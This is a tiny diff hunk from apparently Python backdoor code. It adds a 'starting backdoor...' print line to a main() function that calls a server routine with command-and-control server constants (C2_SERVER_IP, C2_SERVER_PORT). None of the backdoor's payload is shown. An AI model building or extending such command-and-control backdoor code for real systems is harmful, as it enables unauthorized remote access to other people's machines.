@@ -53,6 +53,7 @@ def run():
 
 
 def main():
+    print("starting backdoor...")
     server(C2_SERVER_IP, C2_SERVER_PORT)
     run()
 
